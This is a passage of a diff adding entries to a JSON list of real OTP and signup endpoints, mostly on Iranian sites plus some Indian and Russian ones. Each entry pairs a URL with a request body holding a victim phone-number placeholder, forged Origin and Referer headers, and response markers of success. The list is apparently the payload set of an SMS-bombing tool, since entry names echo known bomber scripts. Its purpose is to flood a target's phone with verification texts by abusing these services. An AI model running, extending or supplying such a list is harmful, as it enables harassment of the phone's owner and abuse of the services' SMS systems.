+ {
+  "url": "https://server.kilid.com/global_auth_api/v1.0/authenticate/login/realm/otp/start?realm=PORTAL",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://kilid.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Kilid"
+ },
+ {
+  "url": "https://api.lendo.ir/api/customer/auth/send-otp",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://lendo.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Lendo"
+ },
+ {
+  "url": "https://my.limoome.com/api/auth/login/otp",
+  "method": "POST",
+  "data": {
+   "mobileNumber": "{intl}",
+   "country": "1"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://limoome.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Limome"
+ },
+ {
+  "url": "https://mahouney.com/fa/Account/RegisterOrLoginByMobileNumber",
+  "method": "POST",
+  "data": {
+   "MobaileNumber": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://mahouney.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Mahouney"
+ },
+ {
+  "url": "https://mamifood.org/Registration.aspx/SendValidationCode",
+  "method": "POST",
+  "data": {
+   "Phone": "{intl}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://mamifood.org",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "MamiFood"
+ },
+ {
+  "url": "https://manoshahr.ir/jq.php",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}",
+   "class_name": "public_login",
+   "function_name": "sendCode"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://manoshahr.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "ManoShahr"
+ },
+ {
+  "url": "https://maxbax.com/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "action": "bakala_send_code",
+   "phone_email": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://maxbax.com",
+   "Referer": "https://maxbax.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "MaxBax"
+ },
+ {
+  "url": "https://mellishoes.ir/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "action": "websima_auth_account_detection",
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://mellishoes.ir",
+   "Referer": "https://mellishoes.ir/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "MelliShoes"
+ },
+ {
+  "url": "https://www.miare.ir/api/otp/driver/request/",
+  "method": "POST",
+  "data": {
+   "phone_number": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.miare.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Miare"
+ },
+ {
+  "url": "https://api.mobit.ir/api/web/v8/register/register",
+  "method": "POST",
+  "data": {
+   "number": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://mobit.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Mobit"
+ },
+ {
+  "url": "https://mobogift.com/signin",
+  "method": "POST",
+  "data": {
+   "username": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://mobogift.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "MoboGift"
+ },
+ {
+  "url": "https://www.nalinoco.com/api/customers/login-register",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}",
+   "step": "1"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.nalinoco.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "NalinoCo"
+ },
+ {
+  "url": "https://www.namava.ir/api/v1.0/accounts/registrations/by-phone/request",
+  "method": "POST",
+  "data": {
+   "UserName": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.namava.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Namava"
+ },
+ {
+  "url": "https://nikanbike.com/",
+  "method": "POST",
+  "data": {
+   "controller": "authentication",
+   "fc": "module",
+   "module": "iverify",
+   "phone_mobile": "{local}",
+   "SubmitCheck": ""
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://nikanbike.com",
+   "Referer": "https://nikanbike.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "NikanBike"
+ },
+ {
+  "url": "https://novinparse.com/Page/PageAction.aspx",
+  "method": "POST",
+  "data": {
+   "Action": "SendVerifyCode",
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://novinparse.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "NovinParse"
+ },
+ {
+  "url": "https://api.paaakar.com/v1/customer/register-login?version=new1",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://paaakar.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Paaakar"
+ },
+ {
+  "url": "https://www.pakhsh.shop/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": "action=digits_check_mob&mobileNo={local}",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://www.pakhsh.shop",
+   "Referer": "https://www.pakhsh.shop/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "PakhshShop"
+ },
+ {
+  "url": "https://client.api.paklean.com/user/resendCode",
+  "method": "POST",
+  "data": {
+   "username": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://paklean.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Paklean"
+ },
+ {
+  "url": "https://parkbag.com/fa/Account/RegisterOrLoginByMobileNumber",
+  "method": "POST",
+  "data": {
+   "MobaileNumber": "{intl}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://parkbag.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "ParkBag"
+ },
+ {
+  "url": "https://api.pashikshoes.com/v1/customer/register-login",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://pashikshoes.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "PashikShoes"
+ },
+ {
+  "url": "https://payagym.com/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}",
+   "action": "kerasno_proform_register_inline_send"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://payagym.com",
+   "Referer": "https://payagym.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "PayaGym"
+ },
+ {
+  "url": "https://piinkstore.ir/api/v1/sessions/login_request",
+  "method": "POST",
+  "data": {
+   "mobile_phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://piinkstore.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "PiinkStore"
+ },
+ {
+  "url": "https://pinket.com/api/cu/v2/phone-verification",
+  "method": "POST",
+  "data": {
+   "phoneNumber": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://pinket.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Pinket"
+ },
+ {
+  "url": "https://primashop.ir/index.php?route=extension/module/websky_otp/send_code",
+  "method": "POST",
+  "data": {
+   "telephone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://primashop.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "PrimaShop"
+ },
+ {
+  "url": "https://queenaccessories.ir/api/v1/sessions/login_request",
+  "method": "POST",
+  "data": {
+   "mobile_phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://queenaccessories.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "QueenAccessories"
+ },
+ {
+  "url": "https://rastaraccessory.ir/api/v1/sessions/login_request",
+  "method": "POST",
+  "data": {
+   "mobile_phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://rastaraccessory.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "RastarAccessory"
+ },
+ {
+  "url": "https://pay.rayanertebat.ir/api/User/Otp",
+  "method": "POST",
+  "data": {
+   "mobileNo": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://rayanertebat.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "RayanErtebat"
+ },
+ {
+  "url": "https://refahtea.ir/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://refahtea.ir",
+   "Referer": "https://refahtea.ir/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "RefahTea"
+ },
+ {
+  "url": "https://messengerg2c4.iranlms.ir/",
+  "method": "POST",
+  "data": {
+   "api_version": "3",
+   "method": "sendCode",
+   "data": {
+    "phone_number": "{intl}",
+    "send_type": "SMS"
+   }
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Rubika"
+ },
+ {
+  "url": "https://safarmarket.com//api/security/v2/user/otp",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://safarmarket.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "SafarMarket"
+ },
+ {
+  "url": "https://setshoe.ir/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "action": "stm_login_register",
+   "type": "mobile",
+   "input": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://setshoe.ir",
+   "Referer": "https://setshoe.ir/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "SetShoe"
+ },
+ {
+  "url": "https://shimashoes.com/api/customer/member/register/",
+  "method": "POST",
+  "data": {
+   "email": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://shimashoes.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "ShimaShoes"
+ },
+ {
+  "url": "https://api.sibbank.ir/v1/auth/login",
+  "method": "POST",
+  "data": {
+   "phone_number": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://sibbank.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Sibbank"
+ },
+ {
+  "url": "https://www.simkhanapi.ir/api/users/registerV2",
+  "method": "POST",
+  "data": {
+   "mobileNumber": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://simkhanapi.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Simkhan"
+ },
+ {
+  "url": "https://app.snapp.taxi/api/api-passenger-oauth/v3/mutotp",
+  "method": "POST",
+  "data": {
+   "cellphone": "{cc}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json, text/plain, */*",
+   "Origin": "https://app.snapp.taxi",
+   "Referer": "https://app.snapp.taxi/",
+   "X-Requested-With": "XMLHttpRequest",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Snapp"
+ },
+ {
+  "url": "https://digitalsignup.snapp.ir/oauth/drivers/api/v1/otp",
+  "method": "POST",
+  "data": {
+   "cellphone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://digitalsignup.snapp.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Snapp Digital"
+ },
+ {
+  "url": "https://digitalsignup.snapp.ir/ds3/api/v3/otp",
+  "method": "POST",
+  "data": {
+   "cellphone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://digitalsignup.snapp.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Snapp Drivers"
+ },
+ {
+  "url": "https://api.snapp.express/mobile/v4/user/loginMobileWithNoPass",
+  "method": "POST",
+  "data": {
+   "cellphone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://snapp.express",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Snapp Express"
+ },
+ {
+  "url": "https://steelalborz.com/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": "action=digits_check_mob&mobileNo={local}",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://steelalborz.com",
+   "Referer": "https://steelalborz.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Steelalborz"
+ },
+ {
+  "url": "https://sunnybook.ir/Home/RegisterUser",
+  "method": "POST",
+  "data": {
+   "mobile": "{intl}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://sunnybook.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "SunnyBook"
+ },
+ {
+  "url": "https://tagmond.com/phone_number",
+  "method": "POST",
+  "data": "phone_number={local}",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://tagmond.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Tagmond"
+ },
+ {
+  "url": "https://tap33.me/api/v2/user",
+  "method": "POST",
+  "data": {
+   "credential": {
+    "phoneNumber": "{local}",
+    "role": "PASSENGER"
+   }
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://tap33.me",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Tap30"
+ },
+ {
+  "url": "https://api.tapsi.ir/api/v2.2/user",
+  "method": "POST",
+  "data": {
+   "credential": {
+    "phoneNumber": "{local}",
+    "role": "DRIVER"
+   },
+   "otpOption": "SMS"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://tapsi.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Tapsi Drivers"
+ },
+ {
+  "url": "https://tikban.com/Account/LoginAndRegister",
+  "method": "POST",
+  "data": {
+   "cellPhone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://tikban.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Tikban"
+ },
+ {
+  "url": "https://titomarket.com/index.php?route=account/login_verify/verify",
+  "method": "POST",
+  "data": {
+   "telephone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://titomarket.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "TitoMarket"
+ },
+ {
+  "url": "https://api.torob.com/a/phone/send-pin/",
+  "method": "GET",
+  "data": {
+   "phone_number": "{local}"
+  },
+  "headers": {
+   "Accept": "application/json, text/plain, */*",
+   "Referer": "https://torob.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Torob"
+ },
+ {
+  "url": "https://ubike.ir/index.php?route=extension/module/websky_otp/send_code",
+  "method": "POST",
+  "data": {
+   "telephone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://ubike.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Ubike"
+ },
+ {
+  "url": "https://api.vandar.io/account/v1/check/mobile",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://vandar.io",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Vandar"
+ },
+ {
+  "url": "https://gateway.wisgoon.com/api/v1/auth/login/",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://wisgoon.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Wisgoon"
+ },
+ {
+  "url": "https://admin.zoodex.ir/api/v1/login/check",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://zoodex.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Zoodex"
+ },
+ {
+  "url": "https://api.achareh.co/v2/accounts/login/?web=true",
+  "method": "POST",
+  "data": {
+   "phone": "+98{phone}",
+   "context": "general"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "achareh.co"
+ },
+ {
+  "url": "https://www.allensolly.com/capillarylogin/validateMobileOrEMail",
+  "method": "POST",
+  "data": {
+   "mobileoremail": "{target}",
+   "name": "markluther"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "allensolly"
+ },
+ {
+  "url": "https://www.justdial.com/functions/whatsappverification.php",
+  "method": "POST",
+  "data": "mob={target}&vcode=&rsend=0&name=deV",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "badal.py:POST"
+ },
+ {
+  "url": "https://mobapi.banimode.com/api/v2/auth/request",
+  "method": "POST",
+  "data": {
+   "phone": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "banimode"
+ },
+ {
+  "url": "https://bimebazar.com/accounts/api/login_sec/",
+  "method": "POST",
+  "data": {
+   "username": "0{phone}",
+   "type": "sms"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "bimebazar.com"
+ },
+ {
+  "url": "https://www.cashify.in/api/cu01/v1/app-link",
+  "method": "GET",
+  "data": {
+   "mn": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "Successfully"
+  ],
+  "name": "cashify"
+ },
+ {
+  "url": "https://www.cashify.in/api/cu01/v1/app-link?mn=",
+  "method": "GET",
+  "data": null,
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [
+   "Successfully"
+  ],
+  "name": "cashify"
+ },
+ {
+  "url": "https://api.delitime.ru/api/v2/signup",
+  "method": "POST",
+  "data": {
+   "SignupForm[username]": "{cc}{target}",
+   "SignupForm[device_type]": "3"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "delitime"
+ },
+ {
+  "url": "https://api.delitime.ru/api/v2/signup",
+  "method": "POST",
+  "data": {
+   "SignupForm[username]": "",
+   "SignupForm[device_type]": "3"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "delitime.ru"
+ },
+ {
+  "url": "https://api.digikala.com/v1/user/authenticate/",
+  "method": "POST",
+  "data": {
+   "backUrl": "/",
+   "otp_call": "false",
+   "username": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "digikala"
+ },
+ {
+  "url": "https://api.digikala.com/v1/user/authenticate/",
+  "method": "POST",
+  "data": {
+   "backUrl": "/",
+   "username": "0{phone}",
+   "otp_call": false,
+   "hash": null
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "digikala.com"
+ },
+ {
+  "url": "https://cyclops.drnext.ir/v1/doctors/auth/send-verification-token",
+  "method": "POST",
+  "data": {
+   "source": "besina",
+   "mobile": "0{phone}",
+   "key": "U2FsdGVkX1+zCbHc0CmLAG4ebLlQNqHSophwTnPEM0FoXqoRPoDTw++WvlGiPsxHCr4zVSSWjJjbvbep14CVNA=="
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "drnext.ir"
+ },
+ {
+  "url": "https://www.drsaina.com/api/v2/authentication/request-totp",
+  "method": "POST",
+  "data": {
+   "phoneNumber": "0{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "drsaina.com"
+ },
+ {
+  "url": "https://www.flipkart.com/api/5/user/otp/generate",
+  "method": "POST",
+  "data": {
+   "loginId": "+{target}"
+  },
+  "headers": {
+   "X-user-agent": "Mozilla/5.0 (X11; Linux x86_64; rv:66.0) Gecko/20100101 Firefox/66.0 FKUA/website/41/website/Desktop",
+   "Origin": "https://www.flipkart.com",
+   "Content-Type": "application/x-www-form-urlencoded",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [
+   "emailMask"
+  ],
+  "name": "flipkart"
+ },
+ {
+  "url": "https://www.flipkart.com/api/5/user/otp/generate",
+  "method": "POST",
+  "data": {
+   "loginId": "+"
+  },
+  "headers": {
+   "X-user-agent": "Mozilla/5.0 (X11; Linux x86_64; rv:66.0) Gecko/20100101 Firefox/66.0 FKUA/website/41/website/Desktop",
+   "Origin": "https://www.flipkart.com",
+   "Content-Type": "application/x-www-form-urlencoded",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [
+   "emailMask"
+  ],
+  "name": "flipkart"
+ },
+ {
+  "url": "https://core.gapfilm.ir/api/v3.2/Account/Login",
+  "method": "POST",
+  "data": {
+   "Method": 1,
+   "PhoneNo": "{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "gapfilm.ir"
+ },
+ {
+  "url": "https://www.gapoon.com/userSignup",
+  "method": "POST",
+  "data": {
+   "mobile": "{target}",
+   "email": "noreply@gmail.com",
+   "name": "LexLuthor"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "1"
+  ],
+  "name": "gapoon"
+ },
+ {
+  "url": "https://www.gapoon.com/userSignup",
+  "method": "POST",
+  "data": {
+   "mobile": "{target}",
+   "email": "SpeedX@gmail.com",
+   "name": "SpeedX"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "1"
+  ],
+  "name": "gapoon"
+ },
+ {
+  "url": "https://www.gapoon.com/userSignup",
+  "method": "POST",
+  "data": {
+   "mobile": "{target}",
+   "email": "a@a.com",
+   "name": "a"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "1"
+  ],
+  "name": "gapoon"
+ },
+ {
+  "url": "https://www.gapoon.com/userSignup",
+  "method": "POST",
+  "data": {
+   "mobile": "",
+   "email": "a@a.com",
+   "name": "a"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "1"
+  ],
+  "name": "gapoon"
+ },
+ {
+  "url": "https://login.housing.com/api/v2/send-otp",
+  "method": "POST",
+  "data": {
+   "phone": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "Sent"
+  ],
+  "name": "housing"
+ },
+ {
+  "url": "https://login.housing.com/api/v2/send-otp",
+  "method": "POST",
+  "data": {
+   "phone": ""
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "Sent"
+  ],
+  "name": "housing"
+ },
+ {
+  "url": "https://ickala.com/",
+  "method": "POST",
+  "data": {
+   "controller": "SendSMS",
+   "fc": "module",
+   "module": "loginbymobile",
+   "SubmitSmsSend": "1",
+   "ajax": "true",
+   "otp_mobile_num": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://ickala.com",
+   "Referer": "https://ickala.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "iCkala"
+ },
+ {
+  "url": "https://app.itoll.com/api/v1/auth/login",
+  "method": "POST",
+  "data": {
+   "mobile": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "itoll"
+ },
+ {
+  "url": "https://api.ivi.ru/mobileapi/user/register/phone/v6",
+  "method": "POST",
+  "data": {
+   "phone": "{cc}{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "ivi"
+ },
+ {
+  "url": "https://api.ivi.ru/mobileapi/user/register/phone/v6",
+  "method": "POST",
+  "data": {
+   "phone": ""
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "ivi.ru"
+ },
+ {
+  "url": "https://api.ivi.ru/mobileapi/user/register/phone/v6/",
+  "method": "POST",
+  "data": {
+   "phone": "{cc}{target}",
+   "device": "Windows+v.43+Chrome+v.7453451",
+   "app_version": "870"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "ivitv"
+ },
+ {
+  "url": "https://janebi.com/signin",
+  "method": "POST",
+  "data": {
+   "user_mobile": "0{phone}",
+   "confirm_code": "",
+   "popup": 1,
+   "signin": 1
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
